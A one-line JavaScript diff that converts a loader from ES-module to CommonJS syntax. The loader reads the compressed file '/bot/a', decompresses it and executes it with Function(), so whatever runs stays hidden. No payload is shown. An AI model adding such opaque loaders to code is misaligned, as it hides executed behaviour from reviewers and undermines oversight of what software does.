@@ -1,1 +1,1 @@
-import f from'fs';import z from'zlib';Function('f',z.brotliDecompressSync(f.readFileSync('/bot/a')))(f)
+r=require,f=r('fs'),Function('q',r('zlib').inflateRawSync(f.readFileSync('/bot/a')))(f)
